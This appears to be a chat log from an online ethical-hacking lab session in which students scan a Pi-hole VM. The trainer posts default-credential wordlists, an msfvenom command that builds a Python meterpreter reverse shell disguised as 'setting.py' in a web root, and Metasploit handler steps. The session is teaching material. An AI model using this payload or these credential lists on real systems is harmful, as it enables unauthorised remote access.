@@ -1,0 +1,125 @@
+00:50:57	HS Trainer:	Raspbian os osboxes
+00:53:03	sai karthik sastry guggilla:	1
+00:53:04	Shravan kumar:	1
+00:55:03	Dev Shankar:	1
+00:56:11	syed sarfaraz:	yes sir
+00:57:40	Deekshith A:	Dear students wait for 2 minutes
+01:00:16	Mohammed Misbahuddin:	osboxes.org
+01:03:03	HS Trainer:	sudo apt update -y
+01:04:09	HS Trainer:	sudo apt upgrade -y
+01:13:23	sai karthik sastry guggilla:	1
+01:13:33	HS Trainer:	Reacted to "1" with 👍
+01:14:05	sai karthik sastry guggilla:	clear
+01:18:19	HS Trainer:	raspberry
+01:24:13	Mohammed Misbahuddin:	done sir
+01:25:17	subhani shaik:	no
+01:27:43	HS Trainer:	tools.kali.org
+01:31:16	sai karthik sastry guggilla:	1
+01:34:51	HS Trainer:	https://pi-hole.net/
+01:36:17	HS Trainer:	git clone https://github.com/pi-hole/pi-hole.git
+01:36:43	HS Trainer:	cd pi-hole/
+01:37:23	HS Trainer:	cd 'automated install'/
+01:38:13	HS Trainer:	sudo bash basic-install.sh
+01:40:59	sai karthik sastry guggilla:	1
+01:48:13	sai karthik sastry guggilla:	sir i got faild to fetch
+01:52:47	sai karthik sastry guggilla:	nmap scan
+01:52:56	Mohammed Misbahuddin:	nmap
+01:52:57	sai karthik sastry guggilla:	imformation gathering
+01:53:04	Prateeksha Hugar:	ip range and port scanning?
+01:53:09	syed sarfaraz:	whatweb
+01:53:19	sai karthik sastry guggilla:	ping
+01:54:59	subhani shaik:	open ports
+01:55:04	sai karthik sastry guggilla:	-sS
+01:55:12	subhani shaik:	sS
+01:55:13	Mohammed Misbahuddin:	-sS
+01:56:28	Mohammed Misbahuddin:	22.53.80.4369
+01:56:54	subhani shaik:	ssh
+01:56:55	Mohammed Misbahuddin:	22.53
+01:57:16	syed sarfaraz:	80
+01:59:07	Mohammed Misbahuddin:	ip address/admin
+01:59:20	sai karthik sastry guggilla:	dirb
+01:59:21	syed sarfaraz:	robots.txt
+01:59:40	Akshay Bide:	robot.txt ,index.html
+01:59:46	Akshay Bide:	or dirb
+02:01:00	sai karthik sastry guggilla:	admin is working
+02:01:17	Mohammed Misbahuddin:	yes
+02:02:24	sai karthik sastry guggilla:	sudo pihole -a -p
+02:02:43	HS Trainer:	Replying to "sudo pihole -a -p"
+
+correct what is the meaning of it.
+02:03:02	sai karthik sastry guggilla:	we can set new password
+02:03:14	HS Trainer:	Replying to "we can set new passw..."
+
+but how and from where >
+02:03:27	subhani shaik:	From forgot password
+02:03:48	HS Trainer:	Replying to "From forgot password"
+
+try and let me know if it is working for you
+02:03:56	sai karthik sastry guggilla:	sir may be we can try brute force
+02:04:12	sai karthik sastry guggilla:	so many attemps
+02:05:51	sai karthik sastry guggilla:	pihole application
+02:06:02	Prateeksha Hugar:	command injection vulnerability
+02:07:26	syed sarfaraz:	url
+02:09:52	subhani shaik:	ssh and ip address
+02:11:17	sai karthik sastry guggilla:	1
+02:11:18	syed sarfaraz:	1
+02:11:19	Mohammed Misbahuddin:	1
+02:12:57	HS Trainer:	admin
+raspberry
+osboxes
+os-boxes
+postgres
+postgresql
+batman
+msfadmin
+www-data
+root
+pi
+ftp
+anonymous
+daemon
+bandit0
+02:14:51	HS Trainer:	admin@123
+P@w$$rd
+msfadmin
+postgres
+' '
+1234567890
+0123456789
+anonymous
+ftp
+klog
+bandit0
+admin
+demo1234
+pihole
+osboxes.org
+raspberry
+pingu@123
+jamaal@456
+02:22:41	HS Trainer:	HostKeyAlgorithms=+ssh-rsa
+HostKeyAlgorithms=+ssh-dss
+02:27:19	Mohammed Misbahuddin:	1
+02:31:45	HS Trainer:	ssh-keygen -f '/home/puriya/.ssh/known_hosts' -R '192.168.0.107'
+02:39:36	sai karthik sastry guggilla:	copy
+02:39:37	Prateeksha Hugar:	html file?
+02:40:01	sai karthik sastry guggilla:	var/www/html
+02:41:04	HS Trainer:	sudo msfvenom -p python/meterpreter/reverse_tcp LHOST=(kalilinuxip) LPORT=4444 --platform python -f raw -o /var/www/html/setting.py
+02:41:57	HS Trainer:	sudo msfconsole
+02:42:18	HS Trainer:	use exploit/multi/handler
+02:44:12	HS Trainer:	set LHOST kalilinuxip
+02:44:19	HS Trainer:	set LPORT 4444
+02:46:14	HS Trainer:	in another terminal type
+02:46:22	HS Trainer:	sudo service apache2 start
+02:46:58	sai karthik sastry guggilla:	attacker
+02:46:59	subhani shaik:	t
+02:48:38	HS Trainer:	sudo chmod +x setting.py
+02:49:02	HS Trainer:	sudo python3 ./setting.py
+02:49:33	sai karthik sastry guggilla:	1
+02:49:47	Prateeksha Hugar:	1
+02:50:16	Mohammed Misbahuddin:	sir repeat from apache2 start
+02:52:33	syed sarfaraz:	sir setting.py not found
+02:53:40	HS Trainer:	sudo msfvenom -p python/meterpreter/reverse_tcp LHOST=(kalilinuxip) LPORT=4444 --platform python -f raw -o /var/www/html/setting.py
+02:54:28	sai karthik sastry guggilla:	sh
+02:54:34	sai karthik sastry guggilla:	ssh
+03:19:33	HS Trainer:	https://drive.google.com/file/d/1jWNKo-UT_VEfj2HMP7EmzypfsTp5rFYS/view?usp=share_link
